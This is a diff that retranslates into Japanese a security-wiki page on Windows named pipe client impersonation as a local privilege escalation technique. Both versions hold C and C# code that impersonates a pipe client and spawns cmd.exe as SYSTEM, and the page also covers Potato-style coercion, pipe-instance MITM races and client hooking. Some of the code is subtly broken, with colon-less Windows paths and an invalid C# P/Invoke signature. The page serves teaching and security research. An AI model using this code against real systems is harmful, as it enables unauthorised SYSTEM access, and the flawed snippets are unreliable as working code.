@@ -1,105 +1,106 @@
-# Named Pipe Client Impersonation
+# <span class="translation-source-anchor" id="named-pipe-client-impersonation"></span>名前付きパイプクライアントの偽装
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Named Pipe Client Impersonation は、named-pipe server thread が接続してきた client の security context を採用できる、local privilege escalation primitive です。実際には、SeImpersonatePrivilege を持つ状態で code を実行できる attacker が、privileged client（例: SYSTEM service）を attacker が制御する pipe に接続させ、ImpersonateNamedPipeClient を呼び出し、生成された token を primary token に duplicate して、client として process を起動します（多くの場合、NT AUTHORITY\SYSTEM）。<sup>[[2]](#references)</sup>
+名前付きパイプのクライアント偽装は、名前付きパイプサーバーのスレッドが、接続してきたクライアントのセキュリティコンテキストを採用できる、ローカルの権限昇格プリミティブです。実際には、SeImpersonatePrivilege を持つコードを実行できる攻撃者は、特権クライアント（例: SYSTEM サービス）を攻撃者が制御するパイプに接続させ、ImpersonateNamedPipeClient を呼び出し、結果のトークンをプライマリトークンに複製して、そのクライアントとしてプロセスを起動します（多くの場合 NT AUTHORITY\SYSTEM）。<sup>[[2]](#references)</sup>
 
-このページでは core technique に焦点を当てます。SYSTEM を自分の pipe に接続させる end-to-end exploit chain については、以下で参照している Potato family のページを確認してください。
+このページでは、基本的な手法に焦点を当てます。SYSTEM を自分のパイプに接続させる、エンドツーエンドのエクスプロイトチェーンについては、以下で参照されている Potato ファミリーのページをご覧ください。
 
-## TL;DR
-- named pipe を作成する: \\.\pipe\<random>。その後、connection を待機する。
-- privileged component（spooler/DCOM/EFSRPC/etc.）に接続させる。
-- pipe から少なくとも 1 つの message を読み込んでから、ImpersonateNamedPipeClient を呼び出す。
-- current thread から impersonation token を OpenThreadToken し、DuplicateTokenEx(TokenPrimary) で duplicate して、CreateProcessWithTokenW/CreateProcessAsUser により SYSTEM process を取得する。<sup>[[2]](#references)</sup>
+## <span class="translation-source-anchor" id="tldr"></span>要約
+- 名前付きパイプを作成します: \\.\pipe\<random> を作成し、接続を待ちます。
+- 特権を持つコンポーネント（spooler/DCOM/EFSRPC など）に接続させます。
+- パイプから少なくとも1つのメッセージを読み取ってから、ImpersonateNamedPipeClient を呼び出します。
+- 現在のスレッドから偽装トークンを開き、DuplicateTokenEx(TokenPrimary) を実行し、CreateProcessWithTokenW/CreateProcessAsUser を使って SYSTEM プロセスを起動します。<sup>[[2]](#references)</sup>
 
-## Requirements and key APIs
-- calling process/thread に通常必要な privileges:
-- 接続してきた client の impersonation を正常に行い、CreateProcessWithTokenW を使用するには SeImpersonatePrivilege。
-- 代わりに、SYSTEM を impersonate した後で CreateProcessAsUser を使用できます。この場合、SeAssignPrimaryTokenPrivilege と SeIncreaseQuotaPrivilege が必要になることがあります（SYSTEM を impersonate している場合、これらは満たされます）。
-- 使用する core APIs:<sup>[[1]](#references)[[4]](#references)</sup>
-- CreateNamedPipe / ConnectNamedPipe
-- ReadFile/WriteFile（impersonation の前に少なくとも 1 つの message を読み込む必要がある）
-- ImpersonateNamedPipeClient and RevertToSelf
-- OpenThreadToken, DuplicateTokenEx(TokenPrimary)
-- CreateProcessWithTokenW or CreateProcessAsUser
-- Impersonation level: client が SecurityImpersonation を許可している必要があります。これにより、local で有用な actions を実行できます（多くの local RPC/named-pipe clients ではこれが default です）。pipe を開く際に、client は SECURITY_SQOS_PRESENT | SECURITY_IDENTIFICATION を使用してこの level を下げることができます。<sup>[[3]](#references)</sup>
+## <span class="translation-source-anchor" id="requirements-and-key-apis"></span>要件と主要な API
+- 呼び出し元のプロセス/スレッドで通常必要となる特権:
+  - 接続してきたクライアントを正常に偽装し、CreateProcessWithTokenW を使用するには、SeImpersonatePrivilege が必要です。
+  - または、SYSTEM を偽装した後に CreateProcessAsUser を使用できます。その場合、SeAssignPrimaryTokenPrivilege と SeIncreaseQuotaPrivilege が必要になることがあります（SYSTEM を偽装している場合は、これらの特権が満たされます）。
+- 使用する主要な API:<sup>[[1]](#references)[[4]](#references)</sup>
+  - 名前付きパイプの作成 / 名前付きパイプへの接続
+  - ReadFile/WriteFile（偽装する前に、少なくとも1つのメッセージを読み取る必要があります）
+  - ImpersonateNamedPipeClient と RevertToSelf
+  - OpenThreadToken、DuplicateTokenEx(TokenPrimary)
+  - CreateProcessWithTokenW または CreateProcessAsUser
+- 偽装レベル: ローカルで有効な操作を行うには、クライアントが SecurityImpersonation を許可している必要があります（多くのローカル RPC/名前付きパイプクライアントの既定値）。パイプを開く際に SECURITY_SQOS_PRESENT | SECURITY_IDENTIFICATION を指定すると、クライアントは偽装レベルを下げることができます。<sup>[[3]](#references)</sup>
 
-## Minimal Win32 workflow (C)
+## <span class="translation-source-anchor" id="minimal-win32-workflow-c"></span>最小限の Win32 ワークフロー（C）
 ```c
 // Minimal skeleton (no error handling hardening for brevity)
 #include <windows.h>
 #include <stdio.h>
 
 int main(void) {
-LPCSTR pipe = "\\\\.\\pipe\\evil";
-HANDLE hPipe = CreateNamedPipeA(
-pipe,
-PIPE_ACCESS_DUPLEX,
-PIPE_TYPE_MESSAGE | PIPE_READMODE_MESSAGE | PIPE_WAIT,
-1, 0, 0, 0, NULL);
+    LPCSTR pipe = "\\\\.\\pipe\\evil";
+    HANDLE hPipe = CreateNamedPipeA(
+        pipe,
+        PIPE_ACCESS_DUPLEX,
+        PIPE_TYPE_MESSAGE | PIPE_READMODE_MESSAGE | PIPE_WAIT,
+        1, 0, 0, 0, NULL);
 
-if (hPipe == INVALID_HANDLE_VALUE) return 1;
+    if (hPipe == INVALID_HANDLE_VALUE) return 1;
 
-// Wait for privileged client to connect (see Triggers section)
-if (!ConnectNamedPipe(hPipe, NULL)) return 2;
+    // Wait for privileged client to connect (see Triggers section)
+    if (!ConnectNamedPipe(hPipe, NULL)) return 2;
 
-// Read at least one message before impersonation
-char buf[4]; DWORD rb = 0; ReadFile(hPipe, buf, sizeof(buf), &rb, NULL);
+    // Read at least one message before impersonation
+    char buf[4]; DWORD rb = 0; ReadFile(hPipe, buf, sizeof(buf), &rb, NULL);
 
-// Impersonate the last message sender
-if (!ImpersonateNamedPipeClient(hPipe)) return 3; // ERROR_CANNOT_IMPERSONATE==1368
+    // Impersonate the last message sender
+    if (!ImpersonateNamedPipeClient(hPipe)) return 3; // ERROR_CANNOT_IMPERSONATE==1368
 
-// Extract and duplicate the impersonation token into a primary token
-HANDLE impTok = NULL, priTok = NULL;
-if (!OpenThreadToken(GetCurrentThread(), TOKEN_ALL_ACCESS, FALSE, &impTok)) return 4;
-if (!DuplicateTokenEx(impTok, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation, TokenPrimary, &priTok)) return 5;
+    // Extract and duplicate the impersonation token into a primary token
+    HANDLE impTok = NULL, priTok = NULL;
+    if (!OpenThreadToken(GetCurrentThread(), TOKEN_ALL_ACCESS, FALSE, &impTok)) return 4;
+    if (!DuplicateTokenEx(impTok, TOKEN_ALL_ACCESS, NULL, SecurityImpersonation, TokenPrimary, &priTok)) return 5;
 
-// Spawn as the client (often SYSTEM). CreateProcessWithTokenW requires SeImpersonatePrivilege.
-STARTUPINFOW si = { .cb = sizeof(si) }; PROCESS_INFORMATION pi = {0};
-if (!CreateProcessWithTokenW(priTok, LOGON_NETCREDENTIALS_ONLY,
-L"C\\\\Windows\\\\System32\\\\cmd.exe", NULL,
-0, NULL, NULL, &si, &pi)) {
-// Fallback: CreateProcessAsUser after you already impersonated SYSTEM
-CreateProcessAsUserW(priTok, L"C\\\\Windows\\\\System32\\\\cmd.exe", NULL,
-NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi);
-}
+    // Spawn as the client (often SYSTEM). CreateProcessWithTokenW requires SeImpersonatePrivilege.
+    STARTUPINFOW si = { .cb = sizeof(si) }; PROCESS_INFORMATION pi = {0};
+    if (!CreateProcessWithTokenW(priTok, LOGON_NETCREDENTIALS_ONLY,
+                                 L"C\\\\Windows\\\\System32\\\\cmd.exe", NULL,
+                                 0, NULL, NULL, &si, &pi)) {
+        // Fallback: CreateProcessAsUser after you already impersonated SYSTEM
+        CreateProcessAsUserW(priTok, L"C\\\\Windows\\\\System32\\\\cmd.exe", NULL,
+                             NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi);
+    }
 
-RevertToSelf(); // Restore original context
-return 0;
+    RevertToSelf(); // Restore original context
+    return 0;
 }
 ```
 Notes:
-- ImpersonateNamedPipeClient が ERROR_CANNOT_IMPERSONATE (1368) を返す場合は、まず pipe から読み取りを行い、client が impersonation を Identification level に制限していないことを確認してください。
-- SecurityImpersonation および TokenPrimary を指定した DuplicateTokenEx を優先して、process 作成に適した primary token を作成してください。
+- ImpersonateNamedPipeClient が ERROR_CANNOT_IMPERSONATE (1368) を返す場合は、先にパイプから読み取っていること、およびクライアントが偽装を Identification レベルに制限していないことを確認してください。
+- プロセスの作成に適したプライマリトークンを作成するには、SecurityImpersonation と TokenPrimary を指定して DuplicateTokenEx を使用してください。
 
-## .NET クイック例
-.NET では、NamedPipeServerStream は RunAsClient を介して impersonation できます。impersonation 後、thread token を duplicate し、process を作成します。
+## <span class="translation-source-anchor" id="net-quick-example"></span>.NET の簡単な例
+.NET では、NamedPipeServerStream の RunAsClient を使って偽装できます。偽装したら、スレッドトークンを複製してプロセスを作成します。
 ```csharp
 using System; using System.IO.Pipes; using System.Runtime.InteropServices; using System.Diagnostics;
 class P {
-[DllImport("advapi32", SetLastError=true)] static extern bool OpenThreadToken(IntPtr t, uint a, bool o, out IntPtr h);
-[DllImport("advapi32", SetLastError=true)] static extern bool DuplicateTokenEx(IntPtr e, uint a, IntPtr sd, int il, int tt, out IntPtr p);
-[DllImport("advapi32", SetLastError=true, CharSet=CharSet.Unicode)] static extern bool CreateProcessWithTokenW(IntPtr hTok, int f, string app, string cmd, int c, IntPtr env, string cwd, ref ProcessStartInfo si, out Process pi);
-static void Main(){
-using var s = new NamedPipeServerStream("evil", PipeDirection.InOut, 1);
-s.WaitForConnection();
-// Ensure client sent something so the token is available
-s.RunAsClient(() => {
-IntPtr t; if(!OpenThreadToken(Process.GetCurrentProcess().Handle, 0xF01FF, false, out t)) return; // TOKEN_ALL_ACCESS
-IntPtr p; if(!DuplicateTokenEx(t, 0xF01FF, IntPtr.Zero, 2, 1, out p)) return; // SecurityImpersonation, TokenPrimary
-var psi = new ProcessStartInfo("C\\Windows\\System32\\cmd.exe");
-Process pi; CreateProcessWithTokenW(p, 2, null, null, 0, IntPtr.Zero, null, ref psi, out pi);
-});
-}
+  [DllImport("advapi32", SetLastError=true)] static extern bool OpenThreadToken(IntPtr t, uint a, bool o, out IntPtr h);
+  [DllImport("advapi32", SetLastError=true)] static extern bool DuplicateTokenEx(IntPtr e, uint a, IntPtr sd, int il, int tt, out IntPtr p);
+  [DllImport("advapi32", SetLastError=true, CharSet=CharSet.Unicode)] static extern bool CreateProcessWithTokenW(IntPtr hTok, int f, string app, string cmd, int c, IntPtr env, string cwd, ref ProcessStartInfo si, out Process pi);
+  static void Main(){
+    using var s = new NamedPipeServerStream("evil", PipeDirection.InOut, 1);
+    s.WaitForConnection();
+    // Ensure client sent something so the token is available
+    s.RunAsClient(() => {
+      IntPtr t; if(!OpenThreadToken(Process.GetCurrentProcess().Handle, 0xF01FF, false, out t)) return; // TOKEN_ALL_ACCESS
+      IntPtr p; if(!DuplicateTokenEx(t, 0xF01FF, IntPtr.Zero, 2, 1, out p)) return; // SecurityImpersonation, TokenPrimary
+      var psi = new ProcessStartInfo("C\\Windows\\System32\\cmd.exe");
+      Process pi; CreateProcessWithTokenW(p, 2, null, null, 0, IntPtr.Zero, null, ref psi, out pi);
+    });
+  }
 }
 ```
-## SYSTEM を自分の pipe に接続させる一般的な trigger/coercion
-これらの technique は、privileged service を named pipe に接続させ、impersonate できるようにします:
-- Print Spooler RPC trigger (PrintSpoofer)
-- DCOM activation/NTLM reflection variants (RoguePotato/JuicyPotato[NG], GodPotato)
-- EFSRPC pipes (EfsPotato/SharpEfsPotato)
 
-詳細な使用方法と互換性については、こちらを参照してください:
+## <span class="translation-source-anchor" id="common-triggerscoercions-to-get-system-to-your-pipe"></span>SYSTEM にパイプへ接続させる一般的なトリガー／強制接続手法
+次の手法を使うと、特権サービスに名前付きパイプへ接続させ、そのサービスになりすますことができます。
+- Print Spooler RPC トリガー（PrintSpoofer）
+- DCOM アクティベーション／NTLM リフレクションの亜種（RoguePotato/JuicyPotato[NG]、GodPotato）
+- EFSRPC パイプ（EfsPotato/SharpEfsPotato）
+
+詳しい使い方と互換性についてはこちらを参照してください。
 
 -
 {{#ref}}
@@ -110,7 +111,7 @@ roguepotato-and-printspoofer.md
 juicypotato.md
 {{#endref}}
 
-service trigger から pipe を作成し、impersonate して SYSTEM を spawn する完全な例が必要な場合は、こちらを参照してください:
+サービスのトリガーを利用してパイプを作成し、偽装して SYSTEM 権限でプロセスを起動する一連の例については、こちらを参照してください。
 
 -
 {{#ref}}
@@ -121,41 +122,42 @@ from-high-integrity-to-system-with-name-pipes.md
 service-triggers.md
 {{#endref}}
 
-## Named Pipe IPC Abuse & MITM (ACLs, First-Instance Races, Client Hooking)
+## <span class="translation-source-anchor" id="named-pipe-ipc-abuse--mitm-acls-first-instance-races-client-hooking"></span>名前付きパイプ IPC の悪用と MITM（ACL、初回インスタンスの競合、クライアントのフック）
 
-privileged service と low-privileged process が `\\.\pipe\...` 経由で通信している場合、その pipe は他の untrusted IPC boundary と同様に扱ってください。classic な server-side impersonation 以外にも、weak pipe ACL、unsafe な creation flags、client-side の trust decision は、local privilege escalation primitive になり得ます。<sup>[[7]](#references)</sup>
+特権サービスと低権限プロセスが `\\.\pipe\...` 経由で通信する場合、そのパイプは他の信頼できない IPC 境界と同様に扱ってください。従来型のサーバー側偽装に加え、脆弱なパイプ ACL、安全でない作成フラグ、クライアント側の信頼判断も、ローカル権限昇格の手段になり得ます。<sup>[[7]](#references)</sup>
 
-### まず candidate pipe を列挙する
-- PowerShell から pipe をすばやく一覧表示する: `Get-ChildItem \\.\pipe\`
-- Sysinternals の `pipelist64.exe` は、instance counts と single-instance pipe の確認に便利です。
-- `SYSTEM` として実行される service が使用する名前、特に helper、updater、launcher、UI broker を優先します。
+### <span class="translation-source-anchor" id="enumerate-candidate-pipes-first"></span>まず候補となるパイプを列挙する
+- PowerShell から手早くパイプを一覧表示します。`Get-ChildItem \\.\pipe\`
+- Sysinternals の `pipelist64.exe` は、インスタンス数や単一インスタンスのパイプを見つけるのに便利です。
+- `SYSTEM` として実行されるサービスが使用する名前を優先してください。特にヘルパー、アップデーター、ランチャー、UI ブローカーが対象です。
 
-### permissive DACL と追加 pipe instance による MITM
-- privileged server と通信できる process は、すでにその protocol を fuzz し、privileged verb を探せます。<sup>[[7]](#references)</sup>
-- より興味深いのは、DACL が pipe object に対して `FILE_GENERIC_WRITE`/`GENERIC_WRITE` を許可している場合です。named pipe では、これは暗黙的に `FILE_CREATE_PIPE_INSTANCE`（`FILE_APPEND_DATA` と同じ bit）を含むため、attacker は同じ名前で別の server instance を作成できます。
-- instance は FIFO order で match されるため、attacker が作成した instance と legitimate instance を interleave できます: `CreateNamedPipe` で rogue instance を作成し、続いて `CreateFile` で同じ pipe name を開き、real client が rogue server instance に接続するのを待ちます。
-- 結果として、original server process を所有する必要なく、privileged IPC を observe、modify、relay、または desynchronize できます。
+### <span class="translation-source-anchor" id="mitm-via-permissive-dacls-and-extra-pipe-instances"></span>緩い DACL と追加のパイプインスタンスを利用した MITM
+- 特権サーバーと通信できるプロセスなら、すでにそのプロトコルをファジングし、特権操作を探ることができます。<sup>[[7]](#references)</sup>
+- より注目すべきなのは、DACL がパイプオブジェクトに対して `FILE_GENERIC_WRITE`/`GENERIC_WRITE` を許可している場合です。名前付きパイプでは、これに `FILE_CREATE_PIPE_INSTANCE` も暗黙的に含まれます（`FILE_APPEND_DATA` は同じビットを共有します）。そのため、攻撃者は同じ名前で別のサーバーインスタンスを作成できます。
+- インスタンスは FIFO 順で割り当てられるため、攻撃者が作成したインスタンスと正規のインスタンスを交互に配置できます。`CreateNamedPipe` で不正なインスタンスを作成し、次に `CreateFile` で同じパイプ名を開いて、正規のクライアントが不正なサーバーインスタンスに接続するのを待ちます。
+- 結果として、元のサーバープロセスを乗っ取らなくても、特権 IPC の監視、改変、中継、または同期の乱れを引き起こせます。
 
-### pipe security descriptor に対する first-instance race
-- `lpSecurityAttributes` は、pipe name の first instance が作成される場合にのみ DACL を定義します。<sup>[[4]](#references)[[7]](#references)</sup>
-- privileged service の起動が遅く、`FILE_FLAG_FIRST_PIPE_INSTANCE` を使用していない場合、attacker は permissive DACL で pipe name を事前作成し、その後 service に attacker が選択した security context で instance を作成させられます。
-- これにより service startup が race condition になります: first instance を先に作成し、その後 weakened ACL を利用して client を connect または MITM します。
-- defender にとっての mitigation であり、attacker にとっての重要な review point は、`CreateNamedPipe(..., dwOpenMode, ...)` に `FILE_FLAG_FIRST_PIPE_INSTANCE` が含まれているか確認することです。含まれていなければ、service の起動前に pre-creation をテストします。
+### <span class="translation-source-anchor" id="first-instance-race-on-pipe-security-descriptors"></span>パイプのセキュリティ記述子に対する初回インスタンスの競合
+- `lpSecurityAttributes` が DACL を定義するのは、パイプ名の最初のインスタンスが作成されるときだけです。<sup>[[4]](#references)[[7]](#references)</sup>
+- 特権サービスの起動が遅く、`FILE_FLAG_FIRST_PIPE_INSTANCE` を使っていない場合、攻撃者は緩い DACL で先にパイプ名を作成し、その後サービスに攻撃者が選んだセキュリティコンテキストで追加インスタンスを作成させることができます。
+- これによりサービスの起動は競合状態になります。最初のインスタンスを確保し、その後、弱体化した ACL を使って後続のクライアントに接続するか、MITM 攻撃を仕掛けます。
+- 防御側にとっての緩和策であり、攻撃側にとって重要な確認ポイントです。`CreateNamedPipe(..., dwOpenMode, ...)`に`FILE_FLAG_FIRST_PIPE_INSTANCE`が含まれているか確認してください。含まれていない場合は、サービスの起動前にパイプを先に作成できるかテストします。
 
-### PID/signature check は hardening であり boundary ではない
-- 一部の product は、`GetNamedPipeClientProcessId`、process image path、または接続 client の Authenticode signer を確認して access を制限しようとします。<sup>[[7]](#references)</sup>
-- これは legitimate client に inject するまでしか有効ではありません: trusted process 内に入れば、server が期待する正確な PID/image/signature context を継承します。
-- split desktop app では、`SYSTEM` service を直接攻撃するよりも、low-privileged UI/helper process に instrumenting する方が簡単なことがよくあります。
+### <span class="translation-source-anchor" id="pidsignature-checks-are-hardening-not-a-boundary"></span>PID／署名の確認は強化策であり、セキュリティ境界ではない
+- 製品によっては、接続クライアントの`GetNamedPipeClientProcessId`、プロセスイメージのパス、または Authenticode 署名者を確認してアクセスを制限しようとします。<sup>[[7]](#references)</sup>
+- これは正規のクライアントにコードを注入するまでしか役に立ちません。信頼されたプロセス内に入れば、サーバーが期待する PID／イメージ／署名のコンテキストをそのまま引き継げます。
+- デスクトップアプリがプロセス分割されている場合、`SYSTEM`サービスを直接攻撃するより、低権限の UI／ヘルパープロセスに計測コードを仕込むほうが簡単なことがよくあります。
 
-### client の I/O model に応じて hook する
-- Synchronous I/O: syscall が buffer を消費する前に `NtWriteFile` を intercept し、`NtReadFile` が return した後に inspect/patch します。<sup>[[7]](#references)</sup>
-- Overlapped I/O: `NtReadFile` で確認した `OVERLAPPED`/`IoStatusBlock` を保存し、`GetOverlappedResult` または該当する wait が完了した後に buffer を inspect します。
-- Completion port: `GetQueuedCompletionStatus` は `NtRemoveIoCompletion` に到達します。return された `ApcContext` は original read で使用された `OVERLAPPED` に link するため、populate 済みの buffer を見つけるための適切な pivot になります。
-- Completion routine (`ReadFileEx`): completion callback は APC として delivery されます。returned data を tamper したり synthetic reply を inject したりする場合は、実際の completion routine を hook し、custom injection には、routine が期待する 3 つの argument を再構成する one-argument `QueueUserAPC` dispatcher を使用します。<sup>[[5]](#references)[[7]](#references)</sup>
+### <span class="translation-source-anchor" id="hook-the-client-according-to-its-io-model"></span>I/O モデルに応じてクライアントをフックする
+- 同期 I/O：システムコールでバッファが消費される前に`NtWriteFile`をインターセプトし、戻った後に`NtReadFile`を調査／パッチします。<sup>[[7]](#references)</sup>
+- オーバーラップ I/O：`NtReadFile`で確認した`OVERLAPPED`／`IoStatusBlock`を保存し、`GetOverlappedResult`の完了後、または該当する待機が完了した後にバッファを調査します。
+- 完了ポート：`GetQueuedCompletionStatus`は`NtRemoveIoCompletion`に到達します。返された`ApcContext`は、元の読み取りで使われた`OVERLAPPED`に結び付いており、データが格納されたバッファを見つけるための適切な手掛かりになります。
+- 完了ルーチン（`ReadFileEx`）：完了コールバックは APC として呼び出されます。返されたデータを改ざんしたり、偽の応答を注入したりする場合は、実際の完了ルーチンをフックします。独自に注入する場合は、引数を1つ取る`QueueUserAPC`ディスパッチャーを使い、ルーチンが期待する3つの引数を再構成します。<sup>[[5]](#references)[[7]](#references)</sup>
 
-### Tooling notes
-- [pipetap](https://sensepost.com/blog/2025/pipetap-a-windows-named-pipe-proxy-tool/) は injected helper DLL 経由で named-pipe traffic を proxy し、editing/replay 用の Burp-like workflow を提供します。<sup>[[6]](#references)</sup>
-- [thats_no_pipe](https://github.com/synacktiv/thats_no_pipe) は Frida-based approach を採用し、`NtReadFile`/`NtWriteFile` と上記の async/completion pivot の hook に重点を置いたうえで、traffic を WebSocket-backed editing workflow に forward します。<sup>[[7]](#references)[[8]](#references)</sup>
+### <span class="translation-source-anchor" id="tooling-notes"></span>ツールに関する補足
+- [pipetap](https://sensepost.com/blog/2025/pipetap-a-windows-named-pipe-proxy-tool/)は、注入したヘルパー DLL を介して名前付きパイプのトラフィックを中継し、Burp のような編集／再送ワークフローを提供します。<sup>[[6]](#references)</sup>
+- [thats_no_pipe](https://github.com/synacktiv/thats_no_pipe)は Frida ベースのアプローチを採用し、`NtReadFile`／`NtWriteFile`と前述の非同期処理／完了処理の手掛かりをフックして、WebSocket を利用した編集ワークフローにトラフィックを転送することに重点を置いています。<sup>[[7]](#references)[[8]](#references)</sup>
+
 ```bash
 pip install pipetap
 ```
@@ -165,26 +167,27 @@ import pipetap
 client = pipetap.Client(("127.0.0.1", 47001))
 client.write(b"OP\x00\x01...")
 ```
-### 運用上の考慮事項
-- Named pipes は low-latency であるため、buffers の編集中に長時間 pause すると、脆弱なサービスで deadlock が発生する可能性があります。<sup>[[7]](#references)</sup>
-- Overlapped/completion-port/APC-driven clients には、単純な `ReadFile`/`WriteFile` detours とは異なる hooks が必要です。
-- 信頼された client への injection は noisy であり、通常は exploit development、protocol reversing、または local lab fuzzing に限定するのが最適です。
 
-## Troubleshooting と注意点
-- `ImpersonateNamedPipeClient` を呼び出す前に、pipe から少なくとも1つの message を read する必要があります。そうしないと `ERROR_CANNOT_IMPERSONATE (1368)` が発生します。<sup>[[1]](#references)</sup>
-- client が `SECURITY_SQOS_PRESENT | SECURITY_IDENTIFICATION` を指定して接続した場合、server は完全な impersonation を実行できません。`GetTokenInformation(TokenImpersonationLevel)` を使用して token の impersonation level を確認してください。<sup>[[3]](#references)</sup>
-- `CreateProcessWithTokenW` では caller に `SeImpersonatePrivilege` が必要です。`ERROR_PRIVILEGE_NOT_HELD (1314)` で失敗した場合は、すでに SYSTEM を impersonate した後に `CreateProcessAsUser` を使用してください。
-- pipe を harden する場合は、pipe の security descriptor が対象 service の接続を許可していることを確認してください。デフォルトでは、`\\.\pipe` 配下の pipes へのアクセスは server の DACL に従います。<sup>[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="operational-considerations"></span>運用上の考慮事項
+- 名前付きパイプは低遅延です。バッファの編集に時間をかけすぎると、堅牢性の低いサービスがデッドロックすることがあります。<sup>[[7]](#references)</sup>
+- オーバーラップ I/O／完了ポート／APC 駆動のクライアントには、単純な`ReadFile`／`WriteFile`の迂回とは異なるフックが必要です。
+- 信頼されたクライアントへのコード注入は目立ちやすく、通常はエクスプロイト開発、プロトコル解析、またはローカルラボでのファジングに限って使うのが最適です。
+
+## <span class="translation-source-anchor" id="troubleshooting-and-gotchas"></span>トラブルシューティングと注意点
+- ImpersonateNamedPipeClient を呼び出す前に、パイプから少なくとも1つのメッセージを読み取る必要があります。そうしないと ERROR_CANNOT_IMPERSONATE (1368) が発生します。<sup>[[1]](#references)</sup>
+- クライアントが SECURITY_SQOS_PRESENT | SECURITY_IDENTIFICATION を指定して接続した場合、サーバーは完全な偽装を行えません。GetTokenInformation(TokenImpersonationLevel) でトークンの偽装レベルを確認してください。<sup>[[3]](#references)</sup>
+- CreateProcessWithTokenW を呼び出す側には SeImpersonatePrivilege が必要です。ERROR_PRIVILEGE_NOT_HELD (1314) で失敗する場合は、SYSTEM への偽装が完了した後に CreateProcessAsUser を使ってください。
+- パイプを強化する場合は、そのセキュリティ記述子で対象サービスの接続を許可してください。既定では、\\.\pipe 配下のパイプへのアクセスはサーバーの DACL に従います。<sup>[[3]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [Windows: ImpersonateNamedPipeClient documentation](https://learn.microsoft.com/en-us/windows/win32/api/namedpipeapi/nf-namedpipeapi-impersonatenamedpipeclient)
-- [2] [ired.team: Windows named pipes privilege escalation](https://ired.team/offensive-security/privilege-escalation/windows-namedpipes-privilege-escalation)
-- [3] [Microsoft: Named Pipe Security and Access Rights](https://learn.microsoft.com/en-us/windows/win32/ipc/named-pipe-security-and-access-rights)
-- [4] [Microsoft: CreateNamedPipe function](https://learn.microsoft.com/en-us/windows/win32/api/winbase/nf-winbase-createnamedpipea)
-- [5] [Microsoft: Named Pipe Server Using Completion Routines](https://learn.microsoft.com/en-us/windows/win32/ipc/named-pipe-server-using-completion-routines)
-- [6] [pipetap – a Windows named pipe proxy tool](https://sensepost.com/blog/2025/pipetap-a-windows-named-pipe-proxy-tool/)
-- [7] [Synacktiv: Hooking Windows Named Pipes](https://www.synacktiv.com/en/publications/hooking-windows-named-pipes.html)
-- [8] [Synacktiv: thats_no_pipe](https://github.com/synacktiv/thats_no_pipe)
+- [1] [Windows: ImpersonateNamedPipeClient のドキュメント](https://learn.microsoft.com/en-us/windows/win32/api/namedpipeapi/nf-namedpipeapi-impersonatenamedpipeclient)
+- [2] [ired.team: Windows 名前付きパイプによる権限昇格](https://ired.team/offensive-security/privilege-escalation/windows-namedpipes-privilege-escalation)
+- [3] [Microsoft: 名前付きパイプのセキュリティとアクセス権](https://learn.microsoft.com/en-us/windows/win32/ipc/named-pipe-security-and-access-rights)
+- [4] [Microsoft: CreateNamedPipe 関数](https://learn.microsoft.com/en-us/windows/win32/api/winbase/nf-winbase-createnamedpipea)
+- [5] [Microsoft: 完了ルーチンを使用する名前付きパイプサーバー](https://learn.microsoft.com/en-us/windows/win32/ipc/named-pipe-server-using-completion-routines)
+- [6] [pipetap – Windows 名前付きパイプのプロキシツール](https://sensepost.com/blog/2025/pipetap-a-windows-named-pipe-proxy-tool/)
+- [7] [Synacktiv: Windows 名前付きパイプのフック](https://www.synacktiv.com/en/publications/hooking-windows-named-pipes.html)
+- [8] [Synacktiv: パイプではありません](https://github.com/synacktiv/thats_no_pipe)
 
 {{#include ../../banners/hacktricks-training.md}}
